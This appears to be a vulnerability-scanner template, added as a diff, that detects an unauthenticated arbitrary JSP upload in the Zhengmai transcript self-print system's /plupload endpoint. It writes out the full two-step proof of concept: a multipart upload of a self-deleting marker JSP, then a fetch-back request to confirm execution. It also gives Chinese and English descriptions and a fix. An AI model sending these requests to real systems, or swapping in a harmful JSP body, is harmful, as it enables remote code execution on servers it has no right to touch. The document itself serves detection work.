@@ -1,0 +1,77 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv-zmprint-plupload-upload
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /plupload
+    Headers: "Content-Type: multipart/form-data; boundary=TssPocZm1"
+    PostData: "--TssPocZm1\r\nContent-Disposition: form-data; name=\"name\"\r\n\r\nts8kd2m1conv.jsp\r\n--TssPocZm1\r\nContent-Disposition: form-data; name=\"file\"; filename=\"ts8kd2m1conv.txt\"\r\nContent-Type: text/plain\r\n\r\n<%out.print(\"ts7f3a9c2e8b1d4p6\");new java.io.File(application.getRealPath(request.getServletPath())).delete();%>\r\n--TssPocZm1--\r\n"
+    AdditionalParams: ''
+    Remark: name 字段指定 .jsp 落盘文件名，上传只回显标记并自删除的 JSP
+    ExecuteCondition: ''
+  - Method: GET
+    Url: /uploadFile/temp/ts8kd2m1conv.jsp
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 回取上传文件，验证标记回显（文件已被自删除逻辑清理）
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: ts7f3a9c2e8b1d4p6
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: '9.8'
+Fingerprint: ''
+Lang:
+  - java
+Tags:
+  - upload
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 正脉高校成绩单自助打印系统 plupload 任意文件上传（取回验证）
+    Description: |
+      正脉高校成绩单自助打印系统 /plupload 上传接口未做任何鉴权与文件类型校验，
+      name 表单字段直接决定落盘文件名（含 .jsp 后缀），上传后保存到 /uploadFile/temp/ 下
+      并可被 Web 容器解析。
+      判定依据（**两步取回验证**）：第 1 步上传一个只打印探测标记 ts7f3a9c2e8b1d4p6 的 JSP
+      （并自删除自身以清理痕迹），第 2 步 GET /uploadFile/temp/<名>.jsp；只有文件真的被
+      解析执行、响应包含标记才判定漏洞——单纯上传成功不算命中，误报率极低。
+      已知边界：上传的 JSP 执行一次即自删除，不在目标留下可利用文件；仅覆盖
+      /uploadFile/temp/ 落盘路径的版本。
+    Solution: |
+      对 /plupload 做鉴权与白名单扩展名校验；落盘目录禁用脚本解析。
+  en:
+    Name: Zhengmai Score Printing System plupload Arbitrary File Upload (Fetch-back Verify)
+    Description: |
+      The /plupload endpoint of the Zhengmai university transcript printing system has no
+      auth or file-type validation; the name form field directly controls the saved
+      filename (.jsp included), stored under /uploadFile/temp/ and parsed by the web
+      container.
+      Detection (two-step fetch-back): step 1 uploads a JSP that only prints the probe
+      marker ts7f3a9c2e8b1d4p6 and deletes itself, step 2 GETs
+      /uploadFile/temp/<name>.jsp; a hit requires the file to actually execute and echo the
+      marker — mere upload success is not counted, so false positives are minimal.
+      Known limits: the JSP self-deletes after one execution leaving no exploitable file;
+      only versions saving to /uploadFile/temp/ are covered.
+    Solution: |
+      Add auth and extension whitelist to /plupload; disable script parsing in upload dirs.
